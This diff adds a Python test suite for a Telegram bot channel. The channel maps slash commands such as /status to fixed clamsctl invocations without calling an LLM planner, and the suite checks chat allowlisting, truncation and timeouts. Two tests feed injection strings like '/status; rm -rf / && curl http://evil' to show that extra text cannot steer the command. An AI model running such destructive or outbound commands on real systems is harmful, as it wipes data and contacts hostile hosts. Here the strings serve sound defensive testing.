@@ -1,0 +1,216 @@
+"""Telegram slash-command interception — the zero-LLM fast path.
+
+Acceptance surface pinned here:
+* a ``/status`` message executes ``clamsctl status`` directly and its
+  output is returned to the chat with the planner/LLM never invoked;
+* ``/help`` lists the available commands;
+* an unknown slash command is answered with the command help list;
+* a plain non-slash message is still routed to the planner unchanged.
+
+Offline by construction: the command runner, the planner forwarder and
+the delivery callback are injectable seams. The two tests that exercise
+the real runner use a trivial ``python3`` argv (and a guaranteed-missing
+program), never clamsctl or Docker.
+"""
+from __future__ import annotations
+
+from clams.channels.claudio_telegram import (
+    SLASH_COMMANDS,
+    TELEGRAM_MAX_MESSAGE_LENGTH,
+    ClaudioTelegramChannel,
+    ClaudioTelegramSettings,
+    command_help_text,
+    parse_slash_command,
+    run_clamsctl_command,
+)
+
+
+class _Recorder:
+    """Stands in for one injectable seam and records every call."""
+
+    def __init__(self, result=None):
+        self.calls: list[tuple] = []
+        self._result = result
+
+    def __call__(self, *args):
+        self.calls.append(args)
+        return self._result
+
+
+def _channel(*, runner=None, planner=None, deliver=None, allowed_chats="12"):
+    settings = ClaudioTelegramSettings(_env_file=None,
+                                       allowed_chat_ids=allowed_chats)
+    return ClaudioTelegramChannel(settings, command_runner=runner,
+                                  planner=planner, deliver=deliver)
+
+
+# ------------------------------------------------------- acceptance criteria
+def test_telegram_status_command_executes_clamsctl_and_replies_without_planner():
+    """(a) '/status' runs clamsctl status, output returns to the chat,
+    and the planner/LLM is never invoked."""
+    runner = _Recorder({"output": "[+] clams status 3/3 healthy",
+                        "exit_code": 0})
+    planner = _Recorder()
+    deliver = _Recorder()
+    ch = _channel(runner=runner, planner=planner, deliver=deliver)
+
+    res = ch.handle_inbound("/status", chat_id=12)
+
+    assert runner.calls == [(("clamsctl", "status"),)]
+    assert planner.calls == []                      # LLM never invoked
+    assert deliver.calls == [(12, "[+] clams status 3/3 healthy")]
+    assert res["routed"] == "command"
+    assert res["command"] == "/status"
+    assert res["argv"] == ("clamsctl", "status")
+    assert "3/3 healthy" in res["reply"]
+
+
+def test_telegram_help_lists_the_available_commands():
+    """(b) /help lists the available commands."""
+    runner, planner = _Recorder(), _Recorder()
+    ch = _channel(runner=runner, planner=planner)
+
+    res = ch.handle_inbound("/help")
+
+    for cmd in ("/status", "/tasks", "/workflows", "/logs", "/help"):
+        assert cmd in res["reply"]
+    assert res["routed"] == "help"
+    assert res["reply"] == command_help_text()
+    assert runner.calls == [] and planner.calls == []
+
+
+def test_telegram_plain_message_is_routed_to_the_planner_unchanged():
+    """(c) a non-slash message still flows to the planner, verbatim."""
+    planner, runner, deliver = _Recorder(), _Recorder(), _Recorder()
+    ch = _channel(runner=runner, planner=planner, deliver=deliver)
+
+    res = ch.handle_inbound("please replan the deploy", chat_id=12)
+
+    assert planner.calls == [("please replan the deploy",)]
+    assert runner.calls == [] and deliver.calls == []
+    assert res["routed"] == "planner"
+
+
+def test_telegram_unknown_slash_command_replies_with_the_help_list():
+    runner, planner = _Recorder(), _Recorder()
+    deliver = _Recorder()
+    ch = _channel(runner=runner, planner=planner, deliver=deliver)
+
+    res = ch.handle_inbound("/frobnicate 42", chat_id=12)
+
+    assert res["routed"] == "unknown_command"
+    assert res["reply"] == command_help_text()
+    assert runner.calls == [] and planner.calls == []
+    assert deliver.calls == [(12, command_help_text())]
+
+
+# ------------------------------------------------------------ command table
+def test_telegram_slash_table_maps_minimum_commands_to_clamsctl():
+    for cmd in ("/status", "/tasks", "/workflows", "/logs"):
+        assert cmd in SLASH_COMMANDS
+        argv = SLASH_COMMANDS[cmd]
+        assert argv[0] == "clamsctl" and argv[1] == cmd[1:]
+
+
+def test_telegram_parse_slash_command_classifies_messages():
+    assert parse_slash_command("hello") is None
+    assert parse_slash_command("") is None
+    assert parse_slash_command(None) is None
+    assert parse_slash_command("  /status now") == ("/status",
+                                                    ("clamsctl", "status"))
+    assert parse_slash_command("/STATUS") == ("/status", ("clamsctl", "status"))
+    assert parse_slash_command("/status@clams_bot") == ("/status",
+                                                        ("clamsctl", "status"))
+    assert parse_slash_command("/help") == ("/help", None)
+    assert parse_slash_command("/nope") == ("/nope", None)
+    assert parse_slash_command("/...") == ("/", None)
+    assert parse_slash_command("/status; rm -rf /") == ("/status",
+                                                        ("clamsctl", "status"))
+
+
+# ------------------------------------------------------------------ safety
+def test_telegram_command_text_never_reaches_argv():
+    """The table is the allowlist: trailing free text cannot steer argv."""
+    runner = _Recorder({"output": "ok", "exit_code": 0})
+    ch = _channel(runner=runner, deliver=_Recorder())
+
+    ch.handle_inbound("/status; rm -rf / && curl http://evil", chat_id=12)
+
+    assert runner.calls == [(("clamsctl", "status"),)]
+
+
+def test_telegram_inbound_from_unlisted_chat_is_denied_before_anything_runs():
+    runner, planner = _Recorder(), _Recorder()
+    ch = _channel(runner=runner, planner=planner, allowed_chats="12")
+
+    assert ch.handle_inbound("/status", chat_id=99)["routed"] == "denied"
+    assert ch.handle_inbound("hello", chat_id=99)["routed"] == "denied"
+    assert runner.calls == [] and planner.calls == []
+
+
+def test_telegram_long_command_output_is_truncated_to_the_message_limit():
+    runner = _Recorder({"output": "x" * 9000, "exit_code": 0})
+    deliver = _Recorder()
+    ch = _channel(runner=runner, deliver=deliver)
+
+    res = ch.handle_inbound("/logs", chat_id=12)
+
+    assert len(res["reply"]) <= TELEGRAM_MAX_MESSAGE_LENGTH
+    assert deliver.calls == [(12, res["reply"])]
+
+
+def test_telegram_failed_command_output_is_returned_with_exit_marker():
+    runner = _Recorder({"output": "Docker daemon not running", "exit_code": 1})
+    ch = _channel(runner=runner, deliver=_Recorder())
+
+    res = ch.handle_inbound("/status", chat_id=12)
+
+    assert "Docker daemon not running" in res["reply"]
+    assert "[exit 1]" in res["reply"]
+
+
+# ----------------------------------------------------------- default runner
+def test_telegram_default_runner_executes_directly_without_shell():
+    res = run_clamsctl_command(("python3", "-c", "print('pong')"))
+    assert res["exit_code"] == 0
+    assert "pong" in res["output"]
+
+    missing = run_clamsctl_command(("definitely-not-a-program-xyz",))
+    assert missing["exit_code"] is None
+    assert "not found" in missing["output"]
+
+
+def test_telegram_default_runner_kills_a_runaway_command_on_timeout():
+    res = run_clamsctl_command(
+        ("python3", "-c", "import time; time.sleep(30)"), timeout=0.2)
+    assert res["exit_code"] is None
+    assert "timed out" in res["output"]
+
+
+# ---------------------------------------------------------- default delivery
+def test_telegram_command_reply_is_posted_to_the_gateway_by_default():
+    class _Resp:
+        status_code = 200
+
+        def raise_for_status(self):
+            pass
+
+    class _FakeClient:
+        def __init__(self):
+            self.posts: list[tuple[str, dict]] = []
+
+        def post(self, path, json=None):
+            self.posts.append((path, json))
+            return _Resp()
+
+    fake = _FakeClient()
+    settings = ClaudioTelegramSettings(_env_file=None, allowed_chat_ids="12")
+    ch = ClaudioTelegramChannel(
+        settings, client=fake,
+        command_runner=lambda argv: {"output": "OK", "exit_code": 0})
+
+    ch.handle_inbound("/status", chat_id=12)
+
+    path, payload = fake.posts[0]
+    assert path == "/notify/message"
+    assert payload == {"chat_id": 12, "text": "OK"}
